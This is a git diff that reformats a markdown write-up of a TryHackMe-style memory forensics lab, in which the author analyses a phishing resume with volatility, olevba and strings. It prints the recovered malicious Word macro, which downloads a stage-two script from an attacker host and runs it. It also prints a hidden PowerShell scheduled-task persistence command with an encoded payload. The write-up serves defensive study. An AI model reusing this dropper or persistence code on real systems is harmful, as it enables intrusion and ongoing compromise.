@@ -86,13 +86,14 @@ The security team was able to flag some suspicious commands executed on the work
 
 I used grep to find `@` symbol in the `.eml` file ad this revealed the answers for the first 2 questions.
 
-  griptape@thm:~/.../Artefacts$ grep "@" Resume\ -\ Application\ for\ Junior\ IT\ Analyst\ Role.eml 
-  From: "westaylor23@outlook.com" <westaylor23@outlook.com>
-  To: "maxine.beck@quicklogisticsorg.onmicrosoft.com"
-    <maxine.beck@quicklogisticsorg.onmicrosoft.com>
-   <JH0PR03MB78541136716E68374440129EA119A@JH0PR03MB7854.apcprd03.prod.outlook.com>
-  Return-Path: westaylor23@outlook.com
-
+```
+   griptape@thm:~/.../Artefacts$ grep "@" Resume\ -\ Application\ for\ Junior\ IT\ Analyst\ Role.eml 
+   From: "westaylor23@outlook.com" <westaylor23@outlook.com>
+   To: "maxine.beck@quicklogisticsorg.onmicrosoft.com"
+     <maxine.beck@quicklogisticsorg.onmicrosoft.com>
+    <JH0PR03MB78541136716E68374440129EA119A@JH0PR03MB7854.apcprd03.prod.outlook.com>
+   Return-Path: westaylor23@outlook.com
+```
 
 
 
@@ -115,6 +116,7 @@ I again used grep to find the name of the attachment.
 
 To get the MD5 hash of the malicious, I had to extract it from the raw memory image using `volatility`.
 
+```
   griptape@thm:~/.../Artefacts$ vol -f WKSTN-2961.raw filescan | grep -iE ".doc"
   0xe58f7e8ae830.0\Windows\System32\shdocvw.dll
   0xe58f86465740  \Users\maxine.beck\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\WQHGZCFI\Resume_WesleyTaylor (002).doc
@@ -137,6 +139,7 @@ To get the MD5 hash of the malicious, I had to extract it from the raw memory im
   -rw-rw-r-- 1 griptape griptape     104938 Aug 21  2023 'Resume - Application for Junior IT Analyst Role.eml'
   -rw-rw-r-- 1 griptape griptape      64000 Dec 22 12:04  Resume_WesleyTaylor.doc
   -rw-rw-r-- 1 griptape griptape 1048485888 Aug 21  2023  WKSTN-2961.raw
+```
 
 Now that I have dumpred the malicious file, I ran `md5sum` against the file.
 
@@ -149,66 +152,67 @@ Now that I have dumpred the malicious file, I ran `md5sum` against the file.
 
 Using the hint from above, I used `olvba` to get the URL for the payload.
 
-griptape@thm:~/.../Artefacts$ olevba Resume_WesleyTaylor.doc 
-XLMMacroDeobfuscator: pywin32 is not installed (only is required if you want to use MS Excel)
-olevba 0.60.2 on Python 3.12.3 - http://decalage.info/python/oletools
-===============================================================================
-FILE: Resume_WesleyTaylor.doc
-Type: OLE
--------------------------------------------------------------------------------
-VBA MACRO ThisDocument.cls 
-in file: Resume_WesleyTaylor.doc - OLE stream: 'Macros/VBA/ThisDocument'
-- - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - 
-(empty macro)
--------------------------------------------------------------------------------
-VBA MACRO NewMacros.bas 
-in file: Resume_WesleyTaylor.doc - OLE stream: 'Macros/VBA/NewMacros'
-- - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - 
-Sub AutoOpen()
-
-spath = "C:\ProgramData\"
-Dim xHttp: Set xHttp = CreateObject("Microsoft.XMLHTTP")
-Dim bStrm: Set bStrm = CreateObject("Adodb.Stream")
-xHttp.Open "GET", "https://files.boogeymanisback.lol/aa2a9c53cbb80416d3b47d85538d9971/update.png", False
-xHttp.Send
-With bStrm
-    .Type = 1
-    .Open
-    .write xHttp.responseBody
-    .savetofile spath & "\update.js", 2
-End With
-
-Set shell_object = CreateObject("WScript.Shell")
-shell_object.Exec ("wscript.exe C:\ProgramData\update.js")
-
-End Sub
-+----------+--------------------+---------------------------------------------+
-|Type      |Keyword             |Description                                  |
-+----------+--------------------+---------------------------------------------+
-|AutoExec  |AutoOpen            |Runs when the Word document is opened        |
-|Suspicious|Open                |May open a file                              |
-|Suspicious|write               |May write to a file (if combined with Open)  |
-|Suspicious|Adodb.Stream        |May create a text file                       |
-|Suspicious|savetofile          |May create a text file                       |
-|Suspicious|Shell               |May run an executable file or a system       |
-|          |                    |command                                      |
-|Suspicious|WScript.Shell       |May run an executable file or a system       |
-|          |                    |command                                      |
-|Suspicious|CreateObject        |May create an OLE object                     |
-|Suspicious|Microsoft.XMLHTTP   |May download files from the Internet         |
-|Suspicious|Exec                |May run an executable file or a system       |
-|          |                    |command using Excel 4 Macros (XLM/XLF)       |
-|Suspicious|Hex Strings         |Hex-encoded strings were detected, may be    |
-|          |                    |used to obfuscate strings (option --decode to|
-|          |                    |see all)                                     |
-|IOC       |https://files.boogey|URL                                          |
-|          |manisback.lol/aa2a9c|                                             |
-|          |53cbb80416d3b47d8553|                                             |
-|          |8d9971/update.png   |                                             |
-|IOC       |update.js           |Executable file name                         |
-|IOC       |wscript.exe         |Executable file name                         |
-+----------+--------------------+---------------------------------------------+
-
+```
+  griptape@thm:~/.../Artefacts$ olevba Resume_WesleyTaylor.doc 
+  XLMMacroDeobfuscator: pywin32 is not installed (only is required if you want to use MS Excel)
+  olevba 0.60.2 on Python 3.12.3 - http://decalage.info/python/oletools
+  ===============================================================================
+  FILE: Resume_WesleyTaylor.doc
+  Type: OLE
+  -------------------------------------------------------------------------------
+  VBA MACRO ThisDocument.cls 
+  in file: Resume_WesleyTaylor.doc - OLE stream: 'Macros/VBA/ThisDocument'
+  - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - 
+  (empty macro)
+  -------------------------------------------------------------------------------
+  VBA MACRO NewMacros.bas 
+  in file: Resume_WesleyTaylor.doc - OLE stream: 'Macros/VBA/NewMacros'
+  - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - 
+  Sub AutoOpen()
+  
+  spath = "C:\ProgramData\"
+  Dim xHttp: Set xHttp = CreateObject("Microsoft.XMLHTTP")
+  Dim bStrm: Set bStrm = CreateObject("Adodb.Stream")
+  xHttp.Open "GET", "https://files.boogeymanisback.lol/aa2a9c53cbb80416d3b47d85538d9971/update.png", False
+  xHttp.Send
+  With bStrm
+      .Type = 1
+      .Open
+      .write xHttp.responseBody
+      .savetofile spath & "\update.js", 2
+  End With
+  
+  Set shell_object = CreateObject("WScript.Shell")
+  shell_object.Exec ("wscript.exe C:\ProgramData\update.js")
+  
+  End Sub
+  +----------+--------------------+---------------------------------------------+
+  |Type      |Keyword             |Description                                  |
+  +----------+--------------------+---------------------------------------------+
+  |AutoExec  |AutoOpen            |Runs when the Word document is opened        |
+  |Suspicious|Open                |May open a file                              |
+  |Suspicious|write               |May write to a file (if combined with Open)  |
+  |Suspicious|Adodb.Stream        |May create a text file                       |
+  |Suspicious|savetofile          |May create a text file                       |
+  |Suspicious|Shell               |May run an executable file or a system       |
+  |          |                    |command                                      |
+  |Suspicious|WScript.Shell       |May run an executable file or a system       |
+  |          |                    |command                                      |
+  |Suspicious|CreateObject        |May create an OLE object                     |
+  |Suspicious|Microsoft.XMLHTTP   |May download files from the Internet         |
+  |Suspicious|Exec                |May run an executable file or a system       |
+  |          |                    |command using Excel 4 Macros (XLM/XLF)       |
+  |Suspicious|Hex Strings         |Hex-encoded strings were detected, may be    |
+  |          |                    |used to obfuscate strings (option --decode to|
+  |          |                    |see all)                                     |
+  |IOC       |https://files.boogey|URL                                          |
+  |          |manisback.lol/aa2a9c|                                             |
+  |          |53cbb80416d3b47d8553|                                             |
+  |          |8d9971/update.png   |                                             |
+  |IOC       |update.js           |Executable file name                         |
+  |IOC       |wscript.exe         |Executable file name                         |
+  +----------+--------------------+---------------------------------------------+
+```
 
 
 
@@ -229,9 +233,10 @@ The name of the process and the file path of the payload is in the `olevba` outp
 
 Using `volatility` with the `psscan` plugin, I could `grep` the output for `wcript.exe` and get the answers for the next 2 questions.
 
+```
   griptape@thm:~/.../Artefacts$ vol -f WKSTN-2961.raw windows.psscan.PsScan | grep "wscript.exe"
   4260  1124  wscript.exe 0xe58f864ca0c0  6 - 3 False 2023-08-21 14:12:47.000000 UTC  N/A Disabled
-
+```
 
 
 9. What is the parent PID of the process that executed the stage 2 payload?
@@ -242,6 +247,7 @@ Using `volatility` with the `psscan` plugin, I could `grep` the output for `wcri
 
 Knowing the URL from the `olevba` output, I ran `strings` against the memory dump and grepped for "https://files.boogeymanisback.lol"
 
+```
   griptape@thm:~/.../Artefacts$ strings WKSTN-2961.raw | grep "https://files.boogeymanisback.lol"
   var url = "https://files.boogeymanisback.lol/aa2a9c53cbb80416d3b47d85538d9971/update.exe"
   https://files.boogeymanisback.lol/aa2a9c53cbb80416d3b47d85538d9971/update.png
@@ -250,7 +256,7 @@ Knowing the URL from the `olevba` output, I ran `strings` against the memory dum
   https://files.boogeymanisback.lol/aa2a9c53cbb80416d3b47d85538d9971/update.png
   var url = "https://files.boogeymanisback.lol/aa2a9c53cbb80416d3b47d85538d9971/update.exe"
   var url = "https://files.boogeymanisback.lol/aa2a9c53cbb80416d3b47d85538d9971/update.exe"
-
+```
 
 
 11. What is the PID of the malicious process used to establish the C2 connection?
@@ -272,6 +278,7 @@ I used the `PsTree` plugin  and grepped for the PID 4260, this gave me the answe
 
 I had to use the `volatility` help for many of the questions and this one was no different. In the help, I found `windows.netscan.NetScan` plugin and thought that might help. Running that plugin and grepping for the PID recvealed the answer.
 
+```
   griptape@thm:~/.../Artefacts$ vol -f WKSTN-2961.raw windows.netscan | grep 6216
   0xe58f812ab6b0.0UDPv4 0.0.0.0 0DB scan*ing fin0shed           6216  updater.exe 2023-08-21 14:12:48.000000 UTC
   0xe58f84d95010  TCPv4 10.10.49.181  63299 128.199.95.189  8080  CLOSED  6216  updater.exe 2023-08-21 14:14:26.000000 UTC
@@ -287,7 +294,7 @@ I had to use the `volatility` help for many of the questions and this one was no
   0xe58f87980570  UDPv4 0.0.0.0 0 * 0   6216  updater.exe 2023-08-21 14:12:48.000000 UTC
   0xe58f87980570  UDPv6 ::  0 * 0   6216  updater.exe 2023-08-21 14:12:48.000000 UTC
   0xe58f87e81bf0  TCPv4 10.10.49.181  63339 128.199.95.189  8080  CLOSED  6216  updater.exe 2023-08-21 14:15:40.000000 UTC
-
+```
 
 
 
@@ -295,6 +302,7 @@ I had to use the `volatility` help for many of the questions and this one was no
 
 Strings and grep came in clutch again for the next 2 questions.
 
+```
   griptape@thm:~/.../Artefacts$ strings WKSTN-2961.raw | grep "Resume_WesleyTaylor"
   Content-Type: application/msword; name="Resume_WesleyTaylor.doc"
   Content-Description: Resume_WesleyTaylor.doc
@@ -317,12 +325,14 @@ Strings and grep came in clutch again for the next 2 questions.
   Resume_WesleyTaylor (002)
   QHGZCFI\Resume_WesleyTaylor (002"B0
   Resume_WesleyTaylor (002)
-
+```
 
 
 15. The attacker implanted a scheduled task right after establishing the c2 callback. What is the full command used by the attacker to maintain persistent access?
 
+```
   griptape@thm:~/.../Artefacts$ strings WKSTN-2961.raw | grep "schtasks /Create"
   BkAGUAcgBzAC4AQQBkAGQAKAAiAEMAbwBvAGsAaQBlACIALAAiAGgAbABGAEsAcwBBAE8AagA9AFkAYgBNAEwANwAxAGsAUgBtAEsAZQBBADUAMAAzAE0AOABWAGoAcwA4AFcAOABXADQAZgBZAD0AIgApADsAJABkAGEAdABhAD0AJAB3AGMALgBEAG8AdwBuAGwAbwBhAGQARABhAHQAYQAoACQAcwBlAHIAKwAkAHQAKQA7ACQAaQB2AD0AJABkAGEAdABhAFsAMAAuAC4AMwBdADsAJABkAGEAdABhAD0AJABkAGEAdABhAFsANAAuAC4AJABkAGEAdABhAC4AbABlAG4AZwB0AGgAXQA7AC0AagBvAGkAbgBbAEMAaABhAHIAWwBdAF0AKAAmACAAJABSACAAJABkAGEAdABhACAAKAAkAEkAVgArACQASwApACkAfABJAEUAWAA=;schtasks /Create /F /SC DAILY /ST 09:00 /TN Updater /TR 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NonI -W hidden -c \"IEX ([Text.Encoding]::UNICODE.GetString([Convert]::FromBase64String((gp HKCU:\Software\Microsoft\Windows\CurrentVersion debug).debug)))\"';'Schtasks persistence established using listener http stored in HKCU:\Software\Microsoft\Windows\CurrentVersion\debug with Updater daily trigger at 09:00.'
+```
 
 
